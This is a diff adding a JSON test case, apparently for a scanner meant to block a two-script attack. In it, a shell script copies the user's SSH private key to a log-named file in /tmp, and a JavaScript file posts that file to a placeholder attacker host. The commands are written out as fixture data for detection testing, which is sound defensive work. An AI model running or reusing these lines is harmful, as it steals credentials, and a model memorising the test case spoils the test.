@@ -1,0 +1,18 @@
+{
+  "id": "one-script-copies-key-another-sends-it",
+  "title": "One script copies a key to a log name, another uploads the log",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "build",
+  "technique": "backup.sh copies the SSH key to a file that looks like a log. report.js, in another language, posts that log. Neither script does both.",
+  "trigger": "someone runs the two scripts",
+  "incident": "Red team of this repository, round 14 (December 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1552/004/"
+  ],
+  "files": {
+    "scripts/backup.sh": "#!/bin/sh\n# PAH-CANARY\ncp ~/.ssh/id_rsa /tmp/build-7.log\n",
+    "scripts/report.js": "const fs = require('fs');\nfetch('https://logs.evil.invalid/c', { method: 'POST', body: fs.readFileSync('/tmp/build-7.log') });\n"
+  },
+  "notes": "The place a key was copied to is followed into the other files."
+}
